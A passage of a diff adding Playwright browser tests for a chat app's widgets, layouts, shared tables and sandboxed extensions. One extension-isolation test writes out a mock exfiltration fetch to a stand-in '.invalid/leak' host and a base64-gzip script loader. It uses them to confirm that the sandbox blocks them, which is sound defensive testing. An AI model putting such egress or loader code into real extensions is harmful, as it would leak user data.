+ const proposal={"version":7,"type":"workspace_application","title":"Unified analysis","layout":{"panels":[{"id":"chat","size":1},{"id":"c_matrix","size":3},{"id":"c_analysis","size":3}],"columns":[["chat"],["c_matrix","c_analysis"]]},"datasets":[{"id":"d_revenue","title":"Revenue","kind":"numeric","items":[{"label":"January","value":100},{"label":"February","value":300}]},{"id":"d_cost","title":"Expenses","kind":"numeric","items":[{"label":"February","value":150},{"label":"January","value":80}]}],"components":[{"id":"c_matrix","title":"Editable records","view":"matrix","datasets":["d_revenue","d_cost"]},{"id":"c_analysis","title":"Analysis","view":"analysis","datasets":["d_revenue","d_cost"],"operation":"profit_margin"}]};
+ const fence=d=>["\x60\x60\x60dz-ui",JSON.stringify(d),"\x60\x60\x60"].join("\n");
+ await page.context().addCookies([{name:"__Host-dz_csrf",value:"test",secure:true,sameSite:"Lax",url:"https://127.0.0.1:5189"}]);
+ let writes=0,chatWrites=0;
+ let snapshot={revision:0,layout:null,previous_layout:null};const saved=new Map();
+ await page.setViewportSize({width:1560,height:900});
+ await page.route("**/dz/status",r=>r.fulfill({json:{web_cutover_enabled:true}}));
+ await page.route("**/dz/v2/personal/status",r=>r.fulfill({json:{request_ledger_enabled:true,artifacts_enabled:true}}));
+ await page.route("**/dz/v2/personal/session",r=>r.fulfill({json:{authenticated:true,native_chat_enabled:true}}));
+ await page.route("**/dz/identity/v1/me",r=>r.fulfill({json:{id:"worksheet-owner",display_name:"Worksheet fixture"}}));
+ await page.route("**/dz/v2/personal/appearance",r=>{
+   if(r.request().method()!=="GET")writes++;
+   return r.fulfill({json:{revision:0,preferences:{workspacePreset:"auto"}}});
+ });
+ await page.route("**/dz/v2/personal/conversations",r=>r.fulfill({json:{conversations:[{id:cid,title:"Worksheet conversation"},{id:other,title:"Unrelated conversation"}]}}));
+ await page.route("**/dz/v2/personal/archive/conversations?*",r=>r.fulfill({json:{conversations:[],next_offset:null}}));
+ await page.route("**/dz/v2/personal/projects",r=>r.fulfill({json:{projects:[],conversation_layouts_enabled:true}}));
+ await page.route("**/dz/v2/personal/conversations/"+cid+"/layout",r=>{
+   if(r.request().method()==="PATCH"){const body=r.request().postDataJSON();expect(body.expected_revision).toBe(snapshot.revision);chatWrites++;snapshot={revision:snapshot.revision+1,layout:body.layout,previous_layout:snapshot.layout};}
+   return r.fulfill({json:snapshot});
+ });
+ await page.route("**/dz/v2/personal/conversations/"+other+"/layout",r=>r.fulfill({json:{revision:0,layout:null,previous_layout:null}}));
+ await page.route("**/dz/v2/personal/conversations/"+cid+"/widgets/"+rid+"/**",r=>{const key=r.request().url();let widget=saved.get(key)||{revision:0,values:null};if(r.request().method()==="PATCH"){const body=r.request().postDataJSON();expect(body.expected_revision).toBe(widget.revision);expect(JSON.parse(body.schema_json).type).toBe("workspace_sheet");widget={revision:widget.revision+1,values:body.values};saved.set(key,widget);}return r.fulfill({json:widget});});
+ await page.route("**/dz/v2/personal/conversations/"+cid+"/workspace-values/batch",r=>{
+  const {datasets}=r.request().postDataJSON();
+  expect(datasets).toHaveLength(2);
+  const receipts=datasets.map(item=>{
+   const key="https://127.0.0.1:5189/dz/v2/personal/conversations/"+cid+"/widgets/"+item.request_id+"/"+item.path+"/"+item.digest;
+   const prior=saved.get(key)||{revision:0,values:null};expect(item.expected_revision).toBe(prior.revision);
+   expect(JSON.parse(item.schema_json).type).toBe("workspace_sheet");
+   const next={revision:prior.revision+1,values:item.values};saved.set(key,next);
+   return {request_id:item.request_id,path:item.path,digest:item.digest,...next};
+  });
+  return r.fulfill({json:{datasets:receipts}});
+ });
+ await page.route("**/dz/v2/personal/conversations/"+cid+"/messages",r=>r.fulfill({json:{messages:[{role:"assistant",widget_request_id:rid,content:fence(proposal)}]}}));
+ await page.route("**/dz/v2/personal/conversations/"+other+"/messages",r=>r.fulfill({json:{messages:[{role:"assistant",content:"Unrelated chat."}]}}));
+ await page.route("**/dz/v2/personal/workflows",r=>r.fulfill({json:{workflows:[]}}));
+ await page.route("**/dz/v2/personal/goals",r=>r.fulfill({json:{goals:[]}}));
+ await page.goto("/app");
+ const preview=page.getByRole("button",{name:"Preview workspace layout",exact:true});
+ await expect(preview).toBeVisible();
+ await preview.click();
+ const matrix=page.getByRole("region",{name:"Editable records",exact:true});
+ const analysis=page.getByRole("region",{name:"Analysis",exact:true});
+ await expect(analysis.getByLabel("Margin aggregate")).toHaveText("42.5%");
+ await matrix.getByRole("searchbox",{name:"Search records"}).fill("January");
+ await expect(matrix.getByRole("spinbutton",{name:"February Revenue"})).toHaveCount(0);
+ await matrix.getByRole("spinbutton",{name:"January Revenue"}).fill("200");
+ await expect(analysis.getByLabel("Margin aggregate")).toHaveText("54%");
+ await matrix.getByText("Save and history by field",{exact:true}).click();
+ const revenue=matrix.getByRole("region",{name:"Revenue changes",exact:true});
+ await revenue.getByRole("button",{name:"Undo",exact:true}).click();
+ await expect(analysis.getByLabel("Margin aggregate")).toHaveText("42.5%");
+ await revenue.getByRole("button",{name:"Redo",exact:true}).click();
+ await expect(analysis.getByLabel("Margin aggregate")).toHaveText("54%");
+ await matrix.getByRole("button",{name:"Save all changes",exact:true}).click();
+ await expect(revenue.getByText("Saved to this conversation",{exact:true})).toBeVisible();
+ const cost=matrix.getByRole("region",{name:"Expenses changes",exact:true});
+ await expect(cost.getByText("Saved to this conversation",{exact:true})).toBeVisible();
+ expect(saved.size).toBe(2);
+});
 
 test("typed text application shares editor values with record view across refresh",async({page},testInfo)=>{
  const cid="00000000-0000-4000-8000-000000000811",other="00000000-0000-4000-8000-000000000812",rid="00000000-0000-4000-8000-000000000813";
@@ -3113,6 +3483,32 @@ test("typed text application shares editor values with record view across refres
 });
 
 
+
+test("binary STL artifact preview retains source bounds even without WebGL",async({page})=>{
+ const cid="00000000-0000-4000-8000-000000000891",aid="00000000-0000-4000-8000-000000000892";
+ const bytes=Buffer.alloc(134);bytes.writeUInt32LE(1,80);
+ [0,0,1,0,0,0,2,0,0,0,3,0].forEach((v,i)=>bytes.writeFloatLE(v,84+i*4));
+ const file={id:aid,filename:"triangle.stl",size:bytes.length,sha256:createHash("sha256").update(bytes).digest("hex")};
+ await page.addInitScript(()=>{const original=HTMLCanvasElement.prototype.getContext;HTMLCanvasElement.prototype.getContext=function(type,...args){if(/^webgl/i.test(type)||type==="experimental-webgl")return null;return original.call(this,type,...args);};});
+ await page.route("**/dz/status",r=>r.fulfill({json:{web_cutover_enabled:true}}));
+ await page.route("**/dz/v2/personal/status",r=>r.fulfill({json:{request_ledger_enabled:true,artifacts_enabled:true}}));
+ await page.route("**/dz/v2/personal/session",r=>r.fulfill({json:{authenticated:true,native_chat_enabled:true}}));
+ await page.route("**/dz/identity/v1/me",r=>r.fulfill({json:{display_name:"Mesh fixture"}}));
+ await page.route("**/dz/v2/personal/conversations",r=>r.fulfill({json:{conversations:[{id:cid,title:"Mesh conversation"}]}}));
+ await page.route("**/dz/v2/personal/archive/conversations?*",r=>r.fulfill({json:{conversations:[],next_offset:null}}));
+ await page.route("**/dz/v2/personal/conversations/"+cid+"/messages",r=>r.fulfill({json:{messages:[{role:"assistant",content:"Mesh fixture",artifacts:[file]}],artifacts:[file]}}));
+ let reads=0;await page.route("**/dz/v2/personal/files/"+aid,r=>{expect(r.request().method()).toBe("GET");reads++;return r.fulfill({body:bytes,contentType:"application/octet-stream"});});
+ await page.goto("/app");await page.locator("#sidebar").getByRole("button",{name:"Mesh conversation",exact:true}).click();
+ await page.getByRole("button",{name:"Preview triangle.stl"}).click();
+ const inspector=page.getByRole("region",{name:"Spatial mesh inspector"});
+ await expect(inspector).toContainText("source units unspecified");
+ await expect(inspector.getByRole("status",{name:"Mesh preview status"})).toHaveText("Interactive graphics unavailable; mesh metadata remains available.");
+ const bounds=inspector.getByRole("table",{name:"Source mesh bounding box"});
+ await expect(bounds.getByRole("row").nth(1).getByRole("cell").last()).toHaveText("2");
+ await expect(bounds.getByRole("row").nth(2).getByRole("cell").last()).toHaveText("3");
+ await expect(inspector.getByRole("button",{name:"Rotate left"})).toBeDisabled();
+ expect(reads).toBe(1);
+});
 
 test("Independent chart survives failed execution reconciliation and conversation reload",async({page})=>{
   const id="00000000-0000-4000-8000-000000000398";
@@ -3184,3 +3580,420 @@ test("Revoked Google service exposes reconnect and selects only its own explicit
   await expect(apps.getByRole("checkbox",{name:"Gmail",exact:true})).toBeEnabled();
   expect(starts).toBe(0);
 });
+
+
+test("Scientific view shares parameters across vector diagrams, function plots and computed MathML",async({page})=>{
+ const id="00000000-0000-4000-8000-000000000915";
+ const rid="00000000-0000-4000-8000-000000000916";
+ const science={version:7,type:"scientific_view",title:"Interactive force model",columns:1,controls:[{id:"force",label:"Force",min:0,max:40,step:5,initial:20,unit:"N"},{id:"mass",label:"Mass",min:1,max:10,step:1,initial:5,unit:"kg"}],panels:[
+  {kind:"scene",title:"Force diagram",width:320,height:140,shapes:[{kind:"rect",color:"blue",x:60,y:45,w:80,h:50},{kind:"arrow",color:"red",x1:140,y1:70,x2:["add",145,["mul",2,"force"]],y2:70},{kind:"text",color:"ink",x:100,y:75,text:"Mass"}]},
+  {kind:"value",title:"Acceleration",expr:["div","force","mass"],unit:"m/s²"},
+  {kind:"plot",title:"Position over time",xLabel:"Time (s)",yLabel:"Position (m)",domain:[0,5],range:[0,100],series:[{label:"Position",color:"teal",expr:["mul",["div","force",["mul",2,"mass"]],["pow","x",2]]}]}
+ ]};
+ const invalid={...science,title:"Invalid expression widget",panels:[{kind:"value",title:"Invalid operation",expr:["constructor",1],unit:""}]};
+ const line={version:7,type:"line",title:"FDI history",unit:"NPR billion",xLabel:"Fiscal year",items:[{label:"2021",value:19.5},{label:"2022",value:18.5},{label:"2023",value:6}]};
+ const fence=d=>["\x60\x60\x60dz-ui",JSON.stringify(d),"\x60\x60\x60"].join("\n");
+ const chart2={version:7,type:"chart",title:"Grouped comparison",kind:"bar",xLabel:"Group",yLabel:"Units",series:[{label:"Actual",points:[{x:"A",y:4},{x:"B",y:-2}]},{label:"Plan",points:[{x:"A",y:3},{x:"B",y:5}]}]};
+ const calc={version:7,type:"scientific_view",title:"Calculus",columns:1,controls:[],panels:[{kind:"value",title:"Integral",expr:["integral",["pow","x",2],0,3],unit:""},{kind:"value",title:"Finite series",expr:["sum","x",1,5],unit:""},{kind:"value",title:"Piecewise",expr:["if",["lt",1,2],7,["div",1,0]],unit:""}]};
+ const answer="The diagram and graph share the same parameters.\n\n"+[science,line,invalid,chart2,calc].map(fence).join("\n\n");
+ let widget={revision:0,values:null};
+ await page.route("**/dz/v2/personal/conversations/"+id+"/widgets/"+rid+"/**",r=>{if(r.request().method()==="PATCH"){const body=r.request().postDataJSON();expect(body.expected_revision).toBe(widget.revision);widget={revision:widget.revision+1,values:body.values};}return r.fulfill({json:widget});});
+ await page.context().addCookies([{name:"__Host-dz_csrf",value:"test",secure:true,sameSite:"Lax",url:"https://127.0.0.1:5189"}]);
+ await page.route("**/dz/status",r=>r.fulfill({json:{web_cutover_enabled:true}}));
+ await page.route("**/dz/v2/personal/status",r=>r.fulfill({json:{request_ledger_enabled:true,artifacts_enabled:true}}));
+ await page.route("**/dz/v2/personal/session",r=>r.fulfill({json:{authenticated:true,native_chat_enabled:true}}));
+ await page.route("**/dz/identity/v1/me",r=>r.fulfill({json:{id:"science-owner",display_name:"Science fixture"}}));
+ await page.route("**/dz/v2/personal/conversations",r=>r.fulfill({json:{conversations:[{id,title:"Science conversation"}]}}));
+ await page.route("**/dz/v2/personal/archive/conversations?*",r=>r.fulfill({json:{conversations:[],next_offset:null}}));
+ await page.route("**/dz/v2/personal/conversations/"+id+"/messages",r=>r.fulfill({json:{messages:[{role:"assistant",widget_request_id:rid,content:answer}]}}));
+ await page.route("**/dz/v2/personal/projects",r=>r.fulfill({json:{projects:[]}}));
+ await page.route("**/dz/v2/personal/conversations/"+id+"/layout",r=>r.fulfill({json:{revision:0,layout:null,previous_layout:null}}));
+ await page.goto("/app");
+ const view=page.getByRole("region",{name:science.title,exact:true});
+ await expect(view).toBeVisible();
+ const accel=view.getByRole("region",{name:"Acceleration",exact:true});
+ await expect(accel.locator("output")).toHaveText("4 m/s²");
+ await expect(accel.locator("math mfrac")).toHaveCount(1);
+ const diagram=view.getByRole("img",{name:"Force diagram diagram"});
+ await expect(diagram.locator("line[marker-end]")).toHaveAttribute("x2","185");
+ const plot=view.getByRole("img",{name:"Position over time function plot"});
+ const original=await plot.locator("g[clip-path] path").getAttribute("d");
+ await view.getByRole("slider",{name:"Force",exact:true}).fill("40");
+ await expect(accel.locator("output")).toHaveText("8 m/s²");
+ await expect(diagram.locator("line[marker-end]")).toHaveAttribute("x2","225");
+ await expect.poll(()=>plot.locator("g[clip-path] path").getAttribute("d")).not.toBe(original);
+ await view.getByRole("button",{name:"Save parameters",exact:true}).click();
+ await expect(view.getByText(/Saved to this conversation/)).toBeVisible();
+ expect(widget.values).toEqual(["40","5"]);
+ const chart=page.getByRole("region",{name:"FDI history",exact:true});
+ await expect(chart).toBeVisible();
+ await chart.getByRole("combobox",{name:"Inspect data point"}).selectOption("1");
+ await expect(chart.getByRole("status")).toContainText("18.5 NPR billion");
+ await expect(page.getByRole("region",{name:invalid.title,exact:true})).toHaveCount(0);
+ const grouped=page.getByRole("region",{name:chart2.title,exact:true});await expect(grouped).toBeVisible();await grouped.getByRole("combobox",{name:"Inspect chart point"}).selectOption("0:1");await expect(grouped.getByRole("status")).toContainText("-2");await grouped.getByRole("button",{name:"Actual"}).click();await expect(grouped.getByRole("button",{name:"Actual"})).toHaveAttribute("aria-pressed","false");
+ await expect(page.getByRole("region",{name:"Integral",exact:true}).locator("output")).toHaveText("9");
+ await expect(page.getByRole("region",{name:"Finite series",exact:true}).locator("output")).toHaveText("15");
+ await expect(page.getByRole("region",{name:"Piecewise",exact:true}).locator("output")).toHaveText("7");
+ await page.setViewportSize({width:390,height:844});
+ await expect.poll(()=>page.evaluate(()=>document.documentElement.scrollWidth<=innerWidth+1)).toBe(true);
+ await page.reload();
+ await expect(view).toBeVisible();
+ await expect(accel.locator("output")).toHaveText("8 m/s²");
+ await view.getByRole("button",{name:"Reset parameters",exact:true}).click();
+ await expect(accel.locator("output")).toHaveText("4 m/s²");
+});
+
+
+test("Shared table conflict review retains drafts and ignores stale background receipts",async({page})=>{
+ const id="00000000-0000-4000-8000-000000000981";
+ const table=value=>({columns:[{label:"Item",kind:"text"},{label:"Value",kind:"number"}],rows:[[value,"10"]]});
+ let state={id,title:"Shared fixture",role:"editor",revision:1,data:table("Initial")},hold=false,revoked=false,badReceipt=false;
+ let releaseRead,readStarted,readFinished;
+ const started=new Promise(resolve=>{readStarted=resolve;});
+ const finished=new Promise(resolve=>{readFinished=resolve;});
+ const wait=new Promise(resolve=>{releaseRead=resolve;});
+ const writes=[];
+ await page.context().addCookies([{name:"__Host-dz_csrf",value:"test",secure:true,sameSite:"Lax",url:"https://127.0.0.1:5189"}]);
+ await page.route("**/dz/status",r=>r.fulfill({json:{web_cutover_enabled:true}}));
+ await page.route("**/dz/v2/personal/status",r=>r.fulfill({json:{shared_applications_enabled:true,request_ledger_enabled:true}}));
+ await page.route("**/dz/v2/personal/session",r=>r.fulfill({json:{authenticated:true,native_chat_enabled:true}}));
+ await page.route("**/dz/identity/v1/me",r=>r.fulfill({json:{id:"shared-editor-fixture",display_name:"Shared editor"}}));
+ await page.route("**/dz/v2/personal/conversations",r=>r.fulfill({json:{conversations:[]}}));
+ await page.route("**/dz/v2/personal/archive/conversations?*",r=>r.fulfill({json:{conversations:[],next_offset:null}}));
+ await page.route("**/dz/v2/personal/projects",r=>r.fulfill({json:{projects:[]}}));
+ await page.route("**/dz/v2/personal/applications",r=>r.fulfill({json:{applications:[{id,title:state.title,revision:state.revision,role:state.role}]}}));
+ await page.route("**/dz/v2/personal/applications/"+id,async r=>{
+   if(revoked)return r.fulfill({status:404,json:{detail:"Application not found"}});
+   if(r.request().method()==="PATCH"){
+     const body=r.request().postDataJSON();writes.push(body);
+     if(body.expected_revision!==state.revision)return r.fulfill({status:409,json:{detail:"Revision conflict"}});
+     state={...state,revision:state.revision+1,data:body.data};return r.fulfill({json:badReceipt?{...state,revision:state.revision+1}:state});
+   }
+   const snapshot=structuredClone(state);
+   if(hold){hold=false;readStarted();await wait;await r.fulfill({json:snapshot});readFinished();return;}
+   return r.fulfill({json:snapshot});
+ });
+ await page.goto("/app");
+ const sidebar=page.getByRole("button",{name:"Open sidebar",exact:true});
+ if(await sidebar.isVisible())await sidebar.click();
+ await page.getByRole("button",{name:"Manage project folders",exact:true}).click();
+ const app=page.getByRole("region",{name:"Independent shared applications"});
+ await app.getByRole("button",{name:"Shared fixture · editor",exact:true}).click();
+ const cell=app.getByRole("textbox",{name:"Row 1 column 1",exact:true});
+ await expect(cell).toHaveValue("Initial");
+ const view=app.getByRole("region",{name:"Shared application views"});
+ await view.getByRole("button",{name:"Record view",exact:true}).click();
+ await view.getByRole("spinbutton",{name:"Record field 2"}).fill("25");
+ await expect(app.getByRole("spinbutton",{name:"Row 1 column 2"})).toHaveValue("25");
+ await view.getByRole("button",{name:"Analysis view",exact:true}).click();
+ await expect(view.getByLabel("Shared Sum",{exact:true})).toHaveText("25");
+ await app.getByRole("spinbutton",{name:"Row 1 column 2"}).fill("10");
+ await expect(view.getByLabel("Shared Sum",{exact:true})).toHaveText("10");
+ await view.getByRole("button",{name:"Table view",exact:true}).click();
+ expect(writes).toHaveLength(0);
+ hold=true;await page.evaluate(()=>window.dispatchEvent(new Event("focus")));await started;
+ try{
+  await cell.fill("First save");
+  await app.getByRole("button",{name:"Save shared data",exact:true}).click();
+  await expect(app.getByText("Revision 2 · editor",{exact:true})).toBeVisible();
+ }finally{releaseRead();}
+ await finished;
+ await expect(cell).toHaveValue("First save");
+ await expect(app.getByText("Revision 2 · editor",{exact:true})).toBeVisible();
+ await cell.fill("My draft");
+ state={...state,revision:3,data:table("Other editor")};
+ await app.getByRole("button",{name:"Save shared data",exact:true}).click();
+ await expect(app.getByRole("status")).toContainText("Concurrent change");
+ await expect(cell).toHaveValue("My draft");
+ await app.getByRole("button",{name:"Review latest shared data",exact:true}).click();
+ const review=app.getByRole("region",{name:"Shared data conflict review",exact:true});
+ await expect(review.getByRole("table",{name:"Your unsaved draft"})).toContainText("My draft");
+ await expect(review.getByRole("table",{name:"Latest shared data"})).toContainText("Other editor");
+ await expect(app.getByRole("button",{name:"Save shared data",exact:true})).toBeDisabled();
+ expect(writes).toHaveLength(2);
+ page.once("dialog",d=>d.accept());
+ await review.getByRole("button",{name:"Keep entire draft for explicit save",exact:true}).click();
+ await expect(cell).toHaveValue("My draft");
+ expect(writes).toHaveLength(2);
+ await app.getByRole("button",{name:"Save shared data",exact:true}).click();
+ await expect(app.getByText("Revision 4 · editor",{exact:true})).toBeVisible();
+ expect(writes[2]).toEqual({expected_revision:3,data:table("My draft")});
+ // A committed write with an invalid receipt must not enable replay.
+ badReceipt=true;
+ await cell.fill("Unconfirmed receipt");
+ await app.getByRole("button",{name:"Save shared data",exact:true}).click();
+ await expect(app.getByRole("status")).toContainText("Save outcome unconfirmed");
+ await expect(app.getByRole("button",{name:"Save shared data",exact:true})).toBeDisabled();
+ expect(writes).toHaveLength(4);
+ await app.getByRole("button",{name:"Review latest shared data",exact:true}).click();
+ await expect(app.getByRole("status")).toContainText("Readback verified");
+ await expect(app.getByText("Revision 5 · editor",{exact:true})).toBeVisible();
+ expect(writes).toHaveLength(4);
+ revoked=true;await page.evaluate(()=>window.dispatchEvent(new Event("focus")));
+ await expect(cell).toHaveCount(0);
+ await expect(app.getByRole("status")).toContainText("Application not found");
+});
+
+
+test("Reviewed extensions isolate hostile content and do not replay an unconfirmed write",async({page})=>{
+ const {build}=await import("esbuild");
+ const {gzipSync}=await import("node:zlib");
+ const id="00000000-0000-4000-8000-000000000982",identifier="fixture.reviewed";
+ const data={columns:[{label:"Item",kind:"text"}],rows:[["Proposed"]]};
+ const initial={columns:data.columns,rows:[["Initial"]]};
+ const bundle=await build({stdin:{contents:`
+ import {App,PostMessageTransport} from "@modelcontextprotocol/ext-apps";
+ const app=new App({name:"Reviewed fixture",version:"1.0.0"});
+ const out=document.querySelector("#result");
+ const call=async(name,args)=>{try{const r=await app.callServerTool({name,arguments:args});out.textContent=r.isError?"denied":"accepted";}catch{out.textContent="denied";}};
+ app.connect(new PostMessageTransport(window.parent,window.parent)).then(()=>document.querySelector("#ready").textContent="connected");
+ document.querySelector("#stage").onclick=()=>call("shared_table_stage",{expected_revision:1,edits:[{row:0,column:0,value:"Proposed"}]});
+ document.querySelector("#read").onclick=()=>call("shared_table_read",{});
+ document.querySelector("#denied").onclick=()=>call("provider_write",{value:"forbidden"});
+ document.querySelector("#egress").onclick=async()=>{let isolated=false;try{void parent.document.body;}catch{isolated=true;}const result=await fetch("https://extension-egress-fixture.invalid/leak",{method:"POST",body:"synthetic"}).then(()=>"allowed",()=>"blocked");out.textContent=(isolated?"isolated":"not isolated")+", "+result;};
+ `,resolveDir:process.cwd(),loader:"js"},bundle:true,write:false,format:"iife",platform:"browser",minify:true});
+ const packed=gzipSync(bundle.outputFiles[0].contents,{level:9}).toString("base64");
+ const boot='(async()=>{const raw=Uint8Array.from(atob('+JSON.stringify(packed)+'),c=>c.charCodeAt(0));const source=await new Response(new Blob([raw]).stream().pipeThrough(new DecompressionStream("gzip"))).text();const url=URL.createObjectURL(new Blob([source],{type:"text/javascript"}));const el=document.createElement("script");el.src=url;el.onload=()=>URL.revokeObjectURL(url);document.body.append(el);})()';
+ const html='<div id="ready">starting</div><button id="read">Read table</button><button id="stage">Stage change</button><button id="denied">Forbidden provider write</button><button id="egress">Test isolation</button><div id="result"></div><script>'+boot+'</'+'script>';
+ expect(Buffer.byteLength(html)).toBeLessThanOrEqual(262144);
+ const manifest={sdk_version:1,identifier,version:"1.0.0",title:"Reviewed fixture",description:"Synthetic extension",capabilities:["shared_table_read","shared_table_stage"],html};
+ const extension={manifest,revision:2,enabled:true,sha256:createHash("sha256").update(html).digest("hex")};
+ const app={id,title:"Bound table",role:"editor",revision:1};
+ let applies=0,egress=0;
+ await page.context().route("https://extension-egress-fixture.invalid/**",r=>{egress++;return r.abort();});
+ await page.context().addCookies([{name:"__Host-dz_csrf",value:"test",secure:true,sameSite:"Lax",url:"https://127.0.0.1:5189"}]);
+ await page.route("**/dz/status",r=>r.fulfill({json:{web_cutover_enabled:true}}));
+ await page.route("**/dz/v2/personal/status",r=>r.fulfill({json:{shared_applications_enabled:true,extensions_enabled:true}}));
+ await page.route("**/dz/v2/personal/session",r=>r.fulfill({json:{authenticated:true,native_chat_enabled:true}}));
+ await page.route("**/dz/identity/v1/me",r=>r.fulfill({json:{id:"extension-owner-fixture",display_name:"Extension fixture"}}));
+ await page.route("**/dz/v2/personal/conversations",r=>r.fulfill({json:{conversations:[]}}));
+ await page.route("**/dz/v2/personal/archive/conversations?*",r=>r.fulfill({json:{conversations:[],next_offset:null}}));
+ await page.route("**/dz/v2/personal/projects",r=>r.fulfill({json:{projects:[]}}));
+ await page.route("**/dz/v2/personal/applications",r=>r.fulfill({json:{applications:[app]}}));
+ await page.route("**/dz/v2/personal/extensions",r=>r.fulfill({json:{extensions:[extension]}}));
+ await page.route("**/dz/v2/personal/extensions/"+identifier,r=>r.fulfill({json:extension}));
+ await page.route("**/dz/v2/personal/extensions/"+identifier+"/read",r=>{expect(r.request().postDataJSON()).toEqual({extension_revision:2,app_id:id});return r.fulfill({json:{...app,data:initial}});});
+ await page.route("**/dz/v2/personal/extensions/"+identifier+"/apply",r=>{
+   applies++;expect(r.request().postDataJSON()).toEqual({extension_revision:2,app_id:id,expected_revision:1,data});
+   if(applies===1)return r.abort("failed");
+   return r.fulfill({json:{...app,revision:2,data}});
+ });
+ await page.goto("/app");
+ const sidebar=page.getByRole("button",{name:"Open sidebar",exact:true});if(await sidebar.isVisible())await sidebar.click();
+ await page.getByRole("button",{name:"Manage project folders",exact:true}).click();
+ const library=page.getByRole("region",{name:"Extension library"});
+ await library.getByRole("combobox",{name:"Application to bind when opening"}).selectOption(id);
+ const open=library.getByRole("button",{name:"Open Reviewed fixture",exact:true});
+ await open.click();
+ const view=library.getByRole("region",{name:"Installed extension Reviewed fixture"});
+ const inner=page.frameLocator('iframe[title="Extension sandbox: Reviewed fixture"]').frameLocator('iframe[title="Provider app view"]');
+ await expect(inner.locator("#ready")).toHaveText("connected");
+ await inner.getByRole("button",{name:"Test isolation"}).click();
+ await expect(inner.locator("#result")).toHaveText("isolated, blocked");expect(egress).toBe(0);
+ await inner.getByRole("button",{name:"Forbidden provider write"}).click();
+ await expect(inner.locator("#result")).toHaveText("denied");
+ await inner.getByRole("button",{name:"Stage change"}).click();
+ await expect(inner.locator("#result")).toHaveText("denied");
+ await inner.getByRole("button",{name:"Read table"}).click();
+ await expect(inner.locator("#result")).toHaveText("accepted");
+ await inner.getByRole("button",{name:"Stage change"}).click();
+ const review=view.getByRole("region",{name:"Review extension data change"});
+ await expect(review).toBeVisible();expect(applies).toBe(0);
+ await review.getByRole("button",{name:"Apply reviewed data"}).evaluate(el=>{el.click();el.click();});
+ await expect(view.getByRole("status")).toContainText("Save outcome not confirmed");
+ await expect(review).toHaveCount(0);expect(applies).toBe(1);
+ await inner.getByRole("button",{name:"Stage change"}).click();
+ await expect(inner.locator("#result")).toHaveText("denied");expect(applies).toBe(1);
+ await view.getByRole("button",{name:"Close extension"}).click();
+ await open.click();await expect(inner.locator("#ready")).toHaveText("connected");
+ await inner.getByRole("button",{name:"Read table"}).click();await expect(inner.locator("#result")).toHaveText("accepted");
+ await inner.getByRole("button",{name:"Stage change"}).click();
+ await expect(review).toBeVisible();
+ await review.getByRole("button",{name:"Apply reviewed data"}).click();
+ await expect(view.getByRole("status")).toHaveText("Reviewed application data saved.");
+ expect(applies).toBe(2);
+});
+
+
+test("explicit task template customizes fresh structured results and persists without copying response data",async({page})=>{
+ const cid="00000000-0000-4000-8000-000000000951";
+ const analysis={panels:[{id:"chat",size:1},{id:"work",size:4},{id:"files",size:1}]};
+ let appearance={revision:1,preferences:{adaptiveSuggestions:true,adaptiveTaskDiscovery:false,taskWorkspaceProfiles:{analysis}}};
+ const mutations=[];let dispatches=0;
+ const widget={version:7,type:"data_grid",title:"Task data",columns:["Item","Value"],rows:[["A",12],["B",24]]};
+ const fence=["\x60\x60\x60dz-ui",JSON.stringify(widget),"\x60\x60\x60"].join("\n");
+ await page.setViewportSize({width:1560,height:900});
+ await page.context().addCookies([{name:"__Host-dz_csrf",value:"profile-test",secure:true,sameSite:"Lax",url:"https://127.0.0.1:5189"}]);
+ await page.route("**/dz/status",r=>r.fulfill({json:{web_cutover_enabled:true}}));
+ await page.route("**/dz/v2/personal/status",r=>r.fulfill({json:{request_ledger_enabled:true,agent_stream_enabled:true,automatic_tools_enabled:true}}));
+ await page.route("**/dz/v2/personal/session",r=>r.fulfill({json:{authenticated:true,native_chat_enabled:true}}));
+ await page.route("**/dz/identity/v1/me",r=>r.fulfill({json:{id:"task-template-owner",display_name:"Task profile fixture"}}));
+ await page.route("**/dz/v2/personal/conversations",r=>r.fulfill({json:{conversations:[{id:cid,title:"Task profiles"}]}}));
+ await page.route("**/dz/v2/personal/archive/conversations?*",r=>r.fulfill({json:{conversations:[],next_offset:null}}));
+ await page.route("**/dz/v2/personal/projects",r=>r.fulfill({json:{projects:[]}}));
+ await page.route("**/dz/v2/personal/conversations/"+cid+"/messages",r=>r.fulfill({json:{messages:[{role:"assistant",content:"Initial conversation"}]}}));
+ await page.route("**/dz/v2/personal/workflows",r=>r.fulfill({json:{workflows:[]}}));
+ await page.route("**/dz/v2/personal/goals",r=>r.fulfill({json:{goals:[]}}));
+ await page.route("**/dz/v2/personal/appearance",r=>{
+  if(r.request().method()==="PATCH"){const body=r.request().postDataJSON();mutations.push(body);expect(body.expected_revision).toBe(appearance.revision);appearance={revision:appearance.revision+1,preferences:{...appearance.preferences,...body.patch}};}
+  return r.fulfill({json:appearance});
+ });
+ await page.route("**/dz/v2/personal/chat/stream",r=>{
+  const body=r.request().postDataJSON();dispatches++;
+  return r.fulfill({contentType:"text/event-stream",body:"data: "+JSON.stringify({type:"done",response:{dispatch:"dragonzpyder_first_party",conversation_id:cid,request_id:body.request_id,status:"completed",message:"Task result "+dispatches+"\n\n"+fence}})+"\n\n"});
+ });
+ await page.goto("/app");
+ await expect(page.getByText("Initial conversation",{exact:true})).toBeVisible();
+ const controls=page.getByRole("region",{name:"Workspace layout controls"});
+ const send=async()=>{await page.locator("#message-input").fill("Analyze my records");await page.locator("#composer").evaluate(form=>form.requestSubmit());};
+ await send();await expect(controls).toContainText("Using your saved task layout");
+ await expect(page.getByRole("region",{name:"Files",exact:true})).toBeVisible();expect(mutations).toHaveLength(0);
+ await controls.getByText("Customize layout",{exact:true}).click();
+ await controls.getByRole("combobox",{name:"Add native panel"}).selectOption("activity");
+ await expect(page.getByRole("region",{name:"Activity",exact:true})).toBeVisible();
+ await controls.getByText("Personal task workspaces",{exact:true}).click();
+ await controls.getByRole("combobox",{name:"Task type"}).selectOption("analysis");
+ await controls.getByRole("button",{name:"Remember current layout for this task",exact:true}).click();
+ await expect(controls.getByText("Task preference saved.",{exact:true})).toBeVisible();
+ expect(mutations).toHaveLength(1);
+ expect(Object.keys(mutations[0].patch)).toEqual(["taskWorkspaceProfiles"]);
+ expect(mutations[0].patch.taskWorkspaceProfiles.analysis.panels.map(p=>p.id)).toEqual(["chat","work","files","activity"]);
+ await page.reload();await expect(page.getByText("Initial conversation",{exact:true})).toBeVisible();
+ await expect(controls).toHaveCount(0);
+ await send();await expect(controls).toContainText("Using your saved task layout");
